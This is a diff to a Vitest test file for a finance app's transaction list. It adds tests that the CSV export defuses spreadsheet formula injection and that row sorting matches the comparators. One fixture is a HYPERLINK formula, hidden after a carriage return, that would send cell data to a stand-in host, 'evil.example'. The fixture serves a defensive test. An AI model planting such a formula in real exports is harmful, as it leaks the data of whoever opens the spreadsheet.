@@ -1,5 +1,5 @@
 import { describe, it, expect } from "vitest";
-import { compareBy, csvText, firstSortDir, initialFilters, inList, listTotals, matchesSearch, searchElsewhere } from "@/app/(auth)/transactions/listState";
+import { compareBy, csvCell, csvText, firstSortDir, initialFilters, inList, listTotals, matchesSearch, searchElsewhere } from "@/app/(auth)/transactions/listState";
 import type { Transaction } from "@/types";
 
 const tx = (over: Partial<Transaction>): Transaction => ({
@@ -78,6 +78,23 @@ describe("the CSV export", () => {
     expect(lines[4]).toBe(`2026-06-10,'=SUM(A1),Expense,Wants,-10.00,"a, b",yes`);
   });
 
+  it("guards formulas behind a bare carriage return or line break", () => {
+    const evil = 'x\r=HYPERLINK("https://evil.example/?"&A1,"Click")';
+    expect(csvCell(evil)).toBe(`"x\n'=HYPERLINK(""https://evil.example/?""&A1,""Click"")"`);
+    expect(csvCell("a\r\n+1")).toBe(`"a\n'+1"`);
+    expect(csvCell("a\n@SUM(1)")).toBe(`"a\n'@SUM(1)"`);
+    expect(csvCell("ok\rfine")).toBe(`"ok\nfine"`);
+    const row = csvText([tx({ description: evil })]).split("\n");
+    expect(row.some((l) => /^[=+\-@\t]/.test(l))).toBe(false);
+  });
+
+  it("guards every leading formula character and quotes only when needed", () => {
+    for (const c of ["=", "+", "-", "@", "\t"]) expect(csvCell(`${c}1`)).toBe(c === "\t" ? `'\t1` : `'${c}1`);
+    expect(csvCell("plain")).toBe("plain");
+    expect(csvCell('say "hi"')).toBe('"say ""hi"""');
+    expect(csvCell("")).toBe("");
+  });
+
   it("adds up per category to the Spent on screen", () => {
     const wants = lines.slice(1).filter((l) => l.split(",")[3] === "Wants" && !l.endsWith("yes"));
     const sum = wants.reduce((s, l) => s + Number(l.split(",")[4]), 0);
@@ -130,5 +147,22 @@ describe("opening the list at a statement's dates", () => {
     expect(initialFilters(null, { from: "2026-12-06", to: "2026-11-01" }).rangeMode).toBe("period");
     expect(initialFilters(null, { from: "yesterday", to: "2026-11-01" }).rangeMode).toBe("period");
     expect(initialFilters(null, { from: null, to: null }).rangeMode).toBe("period");
+  });
+});
+
+describe("sortRows", () => {
+  it("orders exactly as compareBy does, both ways, for every field", async () => {
+    const { sortRows } = await import("@/app/(auth)/transactions/listState");
+    const names = ["LIDL CY", "•  Apple", "Wolt", "lidl cy", "BANK OF CYPRUS", "Apple", "Zara", "  wolt  "];
+    const rows = names.map((description, i) => ({
+      id: `r${i}`, date: `2026-11-${String((i * 7) % 28 + 1).padStart(2, "0")}`, description, amount: (i * 13) % 5,
+      currency: "EUR", category: (["Needs", "Wants", "Savings"] as const)[i % 3], type: "expense", source: "statement", categorySource: "auto", excluded: false,
+    })) as unknown as Parameters<typeof sortRows>[0];
+    for (const field of ["date", "description", "amount", "category"] as const) {
+      for (const dir of ["asc", "desc"] as const) {
+        const expected = [...rows].sort((a, b) => (dir === "desc" ? -compareBy[field](a, b) : compareBy[field](a, b))).map((t) => t.id);
+        expect(sortRows(rows, field, dir).map((t) => t.id)).toEqual(expected);
+      }
+    }
   });
 });
